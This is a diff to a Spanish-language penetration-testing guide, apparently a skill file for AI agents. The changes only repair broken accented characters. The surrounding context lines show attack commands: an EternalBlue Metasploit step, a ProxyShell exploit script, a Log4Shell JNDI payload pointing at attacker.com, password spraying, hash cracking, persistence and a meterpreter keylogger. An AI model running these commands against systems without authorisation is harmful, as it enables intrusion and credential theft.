@@ -2,7 +2,7 @@
 name: performing-external-network-penetration-test
 description: Realizar una prueba de penetraci?n integral de la red externa para identificar
   vulnerabilidades en la infraestructura expuesta a Internet mediante la metodolog?a PTES, el reconocimiento,
-  el escaneo, la explotaci?n y la elaboraci?n de informes.
+  el escaneo, la explotación y la elaboraci?n de informes.
 domain: cybersecurity
 subdomain: penetration-testing
 tags:
@@ -173,7 +173,7 @@ feroxbuster -u https://target.com -w /usr/share/seclists/Discovery/Web-Content/r
   --depth 3 -o ferox_results.txt
 ```
 
-### Validaci?n manual de vulnerabilidades
+### Validación manual de vulnerabilidades
 
 ```bash
 # Check for known CVEs on identified services
@@ -197,9 +197,9 @@ onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp-onesixtyone.txt 203.0.113
 smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/Names/names.txt -t 203.0.113.25
 ```
 
-## Fase 4 ? Explotaci?n
+## Fase 4 ? Explotación
 
-### Explotaci?n de servicios de red
+### Explotación de servicios de red
 
 ```bash
 # Metasploit — EternalBlue (MS17-010) example
@@ -220,7 +220,7 @@ python3 proxyshell_exploit.py -u https://mail.target.com -e admin@target.com
 curl -H 'X-Api-Version: ${jndi:ldap://attacker.com/exploit}' https://target.com/api
 ```
 
-### Explotaci?n de aplicaciones web
+### Explotación de aplicaciones web
 
 ```bash
 # SQL Injection with sqlmap
@@ -250,7 +250,7 @@ sprayhound -U users.txt -p 'Spring2025!' -d target.com -url https://mail.target.
 hashcat -m 5600 captured_ntlmv2.hash /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
 ```
 
-## Fase 5 ? Posexplotaci?n
+## Fase 5 ? Posexplotación
 
 ```bash
 # Establish persistence (authorized testing only)
@@ -329,14 +329,14 @@ meterpreter> keyscan_start
 | P1 ? Cr?tica | 24-48 horas | Aplicar parches a las vulnerabilidades de RCE y deshabilitar los paneles de administraci?n expuestos |
 | P2 ? Alta | 1-2 semanas | Corregir los fallos de inyecci?n e implementar MFA |
 | P3 ? Media | 30 d?as | Reforzar las configuraciones de TLS y a?adir encabezados de seguridad |
-| P4 ? Baja | 60-90 d?as | Eliminar los banners de versi?n y actualizar la documentaci?n |
+| P4 ? Baja | 60-90 d?as | Eliminar los banners de versión y actualizar la documentaci?n |
 
 ## Referencia de herramientas
 
 | Herramienta | Prop?sito | Licencia |
 |------|---------|---------|
 | Nmap | Escaneo de puertos y enumeraci?n de servicios | GPLv2 |
-| Metasploit | Marco de explotaci?n | BSD |
+| Metasploit | Marco de explotación | BSD |
 | Burp Suite Pro | Pruebas de aplicaciones web | Comercial |
 | Nuclei | Escaneo de vulnerabilidades | MIT |
 | Subfinder | Enumeraci?n de subdominios | MIT |
